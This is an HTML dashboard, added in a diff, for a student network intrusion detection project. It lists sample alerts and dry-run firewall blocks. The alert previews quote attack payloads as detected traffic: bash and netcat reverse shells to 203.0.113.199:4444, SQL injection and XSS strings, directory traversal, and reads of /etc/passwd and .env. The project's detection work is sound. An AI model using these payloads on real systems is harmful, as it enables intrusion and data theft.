@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CodeAlpha NIDS — SOC Dashboard</title>
+<style>
+  body { font-family: 'Segoe UI', system-ui, sans-serif; background: #0b1120; color: #e2e8f0; margin: 0; padding: 28px; }
+  .wrap { max-width: 1280px; margin: 0 auto; }
+  header { display: flex; justify-content: space-between; align-items: end; margin-bottom: 24px; border-bottom: 1px solid #1e293b; padding-bottom: 14px; }
+  h1 { margin: 0; color: #38bdf8; font-size: 24px; }
+  .sub { color: #94a3b8; font-size: 13px; margin-top: 4px; }
+  .kpis { display: grid; grid-template-columns: repeat(5, 1fr); gap: 14px; margin-bottom: 24px; }
+  .kpi { background: #131c31; border: 1px solid #1e293b; border-radius: 12px; padding: 16px; }
+  .kpi .lbl { font-size: 11px; color: #94a3b8; text-transform: uppercase; letter-spacing: .06em; }
+  .kpi .num { font-size: 30px; font-weight: 700; margin-top: 6px; }
+  .crit { color: #f87171; } .high { color: #fb923c; } .blue { color: #38bdf8; } .green { color: #4ade80; }
+  .panel { background: #131c31; border: 1px solid #1e293b; border-radius: 12px; padding: 18px; margin-bottom: 22px; }
+  .panel img { width: 100%; border-radius: 8px; display: block; }
+  .controls { display: flex; gap: 10px; margin-bottom: 12px; }
+  input, select { background: #0b1120; color: #e2e8f0; border: 1px solid #334155; padding: 8px 12px; border-radius: 8px; font-size: 13px; }
+  input { flex: 1; }
+  table { width: 100%; border-collapse: collapse; font-size: 13px; }
+  th, td { padding: 10px 12px; text-align: left; border-bottom: 1px solid #1e293b; vertical-align: top; }
+  th { color: #38bdf8; background: #0f172a; }
+  code { background: #0b1120; padding: 2px 6px; border-radius: 4px; font-size: 12px; color: #cbd5e1; }
+  .badge { padding: 2px 8px; border-radius: 999px; font-size: 11px; font-weight: 700; color: #fff; }
+  .sev-CRITICAL { background: #dc2626; } .sev-HIGH { background: #ea580c; }
+  .sev-MEDIUM { background: #ca8a04; } .sev-LOW { background: #0284c7; }
+  .pill { background: #1e293b; border: 1px solid #334155; padding: 2px 8px; border-radius: 6px; font-size: 11px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div>
+      <h1>CodeAlpha NIDS — Security Operations Dashboard</h1>
+      <div class="sub">Intern: Sangharsh Sandesh Dubey (CA/DF1/572068) &bull; Task 4: Network Intrusion Detection System &bull; Rules Loaded: 15</div>
+    </div>
+    <div class="sub">Generated: 2026-12-29 19:43:12</div>
+  </header>
+
+  <div class="kpis">
+    <div class="kpi"><div class="lbl">Packets Inspected</div><div class="num blue">41</div></div>
+    <div class="kpi"><div class="lbl">Total Alerts</div><div class="num">26</div></div>
+    <div class="kpi"><div class="lbl">Critical Alerts</div><div class="num crit">9</div></div>
+    <div class="kpi"><div class="lbl">High Alerts</div><div class="num high">7</div></div>
+    <div class="kpi"><div class="lbl">IPs Blocked</div><div class="num green">4</div></div>
+  </div>
+
+  <div class="panel">
+    <h2 style="margin-top:0;font-size:16px;color:#e2e8f0">Threat Analytics Overview</h2>
+    <img src="ids_dashboard.png" alt="NIDS Analytics Charts">
+  </div>
+
+  <div class="panel">
+    <h2 style="margin-top:0;font-size:16px;color:#e2e8f0">Automated Response — Blocked IPs &amp; Firewall Actions</h2>
+    <table>
+      <thead><tr><th>Source IP</th><th>Severity</th><th>Trigger Reason</th><th>Mode</th><th>Firewall Command</th></tr></thead>
+      <tbody><tr><td><code>198.51.100.44</code></td><td><span class='badge sev-HIGH'>HIGH</span></td><td>ANOMALY TCP SYN Port Scan (8 distinct ports in 30s)</td><td><span class='pill'>DRY_RUN</span></td><td><code>netsh advfirewall firewall add rule name=CodeAlpha_NIDS_Block_198.51.100.44 dir=in action=block remoteip=198.51.100.44</code></td></tr><tr><td><code>203.0.113.77</code></td><td><span class='badge sev-HIGH'>HIGH</span></td><td>SCAN Nikto Web Vulnerability Scanner</td><td><span class='pill'>DRY_RUN</span></td><td><code>netsh advfirewall firewall add rule name=CodeAlpha_NIDS_Block_203.0.113.77 dir=in action=block remoteip=203.0.113.77</code></td></tr><tr><td><code>198.51.100.88</code></td><td><span class='badge sev-CRITICAL'>CRITICAL</span></td><td>ANOMALY SSH Brute-Force Attempt (5 connections in 30s)</td><td><span class='pill'>DRY_RUN</span></td><td><code>netsh advfirewall firewall add rule name=CodeAlpha_NIDS_Block_198.51.100.88 dir=in action=block remoteip=198.51.100.88</code></td></tr><tr><td><code>203.0.113.199</code></td><td><span class='badge sev-HIGH'>HIGH</span></td><td>ANOMALY Possible DNS Tunneling (len=55, entropy=3.95)</td><td><span class='pill'>DRY_RUN</span></td><td><code>netsh advfirewall firewall add rule name=CodeAlpha_NIDS_Block_203.0.113.199 dir=in action=block remoteip=203.0.113.199</code></td></tr></tbody>
+    </table>
+  </div>
+
+  <div class="panel">
+    <h2 style="margin-top:0;font-size:16px;color:#e2e8f0">Intrusion Alert Feed</h2>
+    <div class="controls">
+      <input id="search" type="text" placeholder="Filter by IP, SID, rule message, or class...">
+      <select id="sevFilter">
+        <option value="">All Severities</option>
+        <option value="CRITICAL">CRITICAL</option>
+        <option value="HIGH">HIGH</option>
+        <option value="MEDIUM">MEDIUM</option>
+        <option value="LOW">LOW</option>
+      </select>
+    </div>
+    <table>
+      <thead><tr><th>Time</th><th>SID</th><th>Severity</th><th>Mode</th><th>Source &rarr; Dest</th><th>Message</th><th>Response</th></tr></thead>
+      <tbody id="alertBody"></tbody>
+    </table>
+  </div>
+</div>
+
+<script>
+const ALERTS = [{"timestamp": "2026-12-29T14:11:16Z", "sid": 1000001, "severity": "MEDIUM", "classtype": "attempted-recon", "message": "SCAN ICMP Echo Request Detected", "protocol": "ICMP", "src_ip": "198.51.100.44", "src_port": null, "dst_ip": "192.168.10.10", "dst_port": null, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "....ping"}, {"timestamp": "2026-12-29T14:11:17Z", "sid": 1000001, "severity": "MEDIUM", "classtype": "attempted-recon", "message": "SCAN ICMP Echo Request Detected", "protocol": "ICMP", "src_ip": "198.51.100.44", "src_port": null, "dst_ip": "192.168.10.20", "dst_port": null, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "....ping"}, {"timestamp": "2026-12-29T14:11:17Z", "sid": 1000001, "severity": "MEDIUM", "classtype": "attempted-recon", "message": "SCAN ICMP Echo Request Detected", "protocol": "ICMP", "src_ip": "198.51.100.44", "src_port": null, "dst_ip": "192.168.10.50", "dst_port": null, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "....ping"}, {"timestamp": "2026-12-29T14:11:18Z", "sid": 2000001, "severity": "HIGH", "classtype": "attempted-recon", "message": "ANOMALY TCP SYN Port Scan (8 distinct ports in 30s)", "protocol": "TCP", "src_ip": "198.51.100.44", "src_port": 44443, "dst_ip": "192.168.10.50", "dst_port": 443, "detection_mode": "ANOMALY", "action_taken": "DRY_RUN_BLOCKED", "payload_preview": ""}, {"timestamp": "2026-12-29T14:11:19Z", "sid": 1000002, "severity": "HIGH", "classtype": "attempted-recon", "message": "SCAN TCP XMAS Stealth Scan Detected", "protocol": "TCP", "src_ip": "198.51.100.44", "src_port": 45001, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": ""}, {"timestamp": "2026-12-29T14:11:19Z", "sid": 1000003, "severity": "HIGH", "classtype": "attempted-recon", "message": "SCAN TCP NULL Scan Detected", "protocol": "TCP", "src_ip": "198.51.100.44", "src_port": 45002, "dst_ip": "192.168.10.50", "dst_port": 443, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": ""}, {"timestamp": "2026-12-29T14:11:20Z", "sid": 1000004, "severity": "HIGH", "classtype": "attempted-recon", "message": "SCAN Nmap Scripting Engine User-Agent", "protocol": "TCP", "src_ip": "198.51.100.44", "src_port": 46001, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET / HTTP/1.1..User-Agent: Nmap Scripting Engine...."}, {"timestamp": "2026-12-29T14:11:21Z", "sid": 1000005, "severity": "HIGH", "classtype": "web-application-attack", "message": "SCAN Nikto Web Vulnerability Scanner", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 46002, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "DRY_RUN_BLOCKED", "payload_preview": "GET /admin HTTP/1.1..User-Agent: Nikto/2.5.0...."}, {"timestamp": "2026-12-29T14:11:22Z", "sid": 1000006, "severity": "CRITICAL", "classtype": "web-application-attack", "message": "SCAN SQLMap Automated Scanner", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 46003, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /search?q=1 HTTP/1.1..User-Agent: sqlmap/1.8...."}, {"timestamp": "2026-12-29T14:11:24Z", "sid": 1000010, "severity": "CRITICAL", "classtype": "web-application-attack", "message": "EXPLOIT SQL Injection UNION SELECT Attempt", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47000, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /items?id=1 UNION SELECT username,password FROM users HTTP/1.1..Host: portal"}, {"timestamp": "2026-12-29T14:11:25Z", "sid": 1000011, "severity": "CRITICAL", "classtype": "web-application-attack", "message": "EXPLOIT SQL Injection Boolean Tautology", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47001, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "POST /login HTTP/1.1..Host: portal.local....user=admin' OR 1=1 --"}, {"timestamp": "2026-12-29T14:11:27Z", "sid": 1000012, "severity": "CRITICAL", "classtype": "web-application-attack", "message": "EXPLOIT Reflected XSS Script Tag", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47002, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /search?q=<script>alert('xss')</script> HTTP/1.1..Host: portal.local...."}, {"timestamp": "2026-12-29T14:11:28Z", "sid": 1000013, "severity": "CRITICAL", "classtype": "web-application-attack", "message": "EXPLOIT Directory Traversal Attempt", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47003, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /download?file=../../config/db.ini HTTP/1.1..Host: portal.local...."}, {"timestamp": "2026-12-29T14:11:30Z", "sid": 1000014, "severity": "HIGH", "classtype": "attempted-recon", "message": "EXPLOIT Sensitive File Access (.env)", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47004, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /.env HTTP/1.1..Host: portal.local...."}, {"timestamp": "2026-12-29T14:11:31Z", "sid": 1000015, "severity": "CRITICAL", "classtype": "attempted-user", "message": "EXPLOIT Sensitive File Access (/etc/passwd)", "protocol": "TCP", "src_ip": "203.0.113.77", "src_port": 47005, "dst_ip": "192.168.10.50", "dst_port": 80, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "GET /view?path=/etc/passwd HTTP/1.1..Host: portal.local...."}, {"timestamp": "2026-12-29T14:11:32Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52000, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:32Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52001, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:33Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52002, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:33Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52003, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:33Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52004, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:33Z", "sid": 2000002, "severity": "CRITICAL", "classtype": "attempted-admin", "message": "ANOMALY SSH Brute-Force Attempt (5 connections in 30s)", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52004, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "ANOMALY", "action_taken": "DRY_RUN_BLOCKED", "payload_preview": ""}, {"timestamp": "2026-12-29T14:11:34Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52005, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:34Z", "sid": 1000022, "severity": "MEDIUM", "classtype": "attempted-admin", "message": "POLICY SSH Client Connection Attempt", "protocol": "TCP", "src_ip": "198.51.100.88", "src_port": 52006, "dst_ip": "192.168.10.50", "dst_port": 22, "detection_mode": "SIGNATURE", "action_taken": "ALERT_LOGGED", "payload_preview": "SSH-2.0-libssh_0.10.5.."}, {"timestamp": "2026-12-29T14:11:35Z", "sid": 2000004, "severity": "HIGH", "classtype": "trojan-activity", "message": "ANOMALY Possible DNS Tunneling (len=55, entropy=3.95)", "protocol": "DNS", "src_ip": "203.0.113.199", "src_port": 55012, "dst_ip": "192.168.10.53", "dst_port": 53, "detection_mode": "ANOMALY", "action_taken": "DRY_RUN_BLOCKED", "payload_preview": "a7f9c2e8b1d40f3a9e8c7b6a5d4e3f2a1b0c9d8e7f6a5b4c3d2e1f0.exfil.lab-domain.example"}, {"timestamp": "2026-12-29T14:11:37Z", "sid": 1000020, "severity": "CRITICAL", "classtype": "trojan-activity", "message": "MALWARE Reverse Shell Command Indicator", "protocol": "TCP", "src_ip": "203.0.113.199", "src_port": 49001, "dst_ip": "192.168.10.50", "dst_port": 4444, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "cmd=/bin/bash -i >& /dev/tcp/203.0.113.199/4444 0>&1"}, {"timestamp": "2026-12-29T14:11:38Z", "sid": 1000021, "severity": "CRITICAL", "classtype": "trojan-activity", "message": "MALWARE Netcat Reverse Shell Probe", "protocol": "TCP", "src_ip": "203.0.113.199", "src_port": 49002, "dst_ip": "192.168.10.50", "dst_port": 4444, "detection_mode": "SIGNATURE", "action_taken": "ALREADY_BLOCKED", "payload_preview": "nc -e /bin/sh 203.0.113.199 4444"}];
+const body = document.getElementById('alertBody');
+const search = document.getElementById('search');
+const sevFilter = document.getElementById('sevFilter');
+
+function esc(s) {
+  return String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+function render() {
+  const q = search.value.trim().toLowerCase();
+  const sev = sevFilter.value;
+  const filtered = ALERTS.filter(a => {
+    if (sev && a.severity !== sev) return false;
+    if (!q) return true;
+    const hay = `${a.sid} ${a.src_ip} ${a.dst_ip} ${a.message} ${a.classtype} ${a.protocol}`.toLowerCase();
+    return hay.includes(q);
+  });
+  body.innerHTML = filtered.map(a => `
+    <tr>
+      <td><code>${esc(a.timestamp.slice(11, 19))}</code></td>
+      <td><code>${esc(a.sid)}</code></td>
+      <td><span class="badge sev-${esc(a.severity)}">${esc(a.severity)}</span></td>
+      <td><span class="pill">${esc(a.detection_mode)}</span></td>
+      <td><code>${esc(a.src_ip)}</code> &rarr; <code>${esc(a.dst_ip)}</code></td>
+      <td>${esc(a.message)}</td>
+      <td><code>${esc(a.action_taken)}</code></td>
+    </tr>`).join('') || '<tr><td colspan="7" style="color:#94a3b8">No matching alerts.</td></tr>';
+}
+
+search.addEventListener('input', render);
+sevFilter.addEventListener('change', render);
+render();
+</script>
+</body>
+</html>
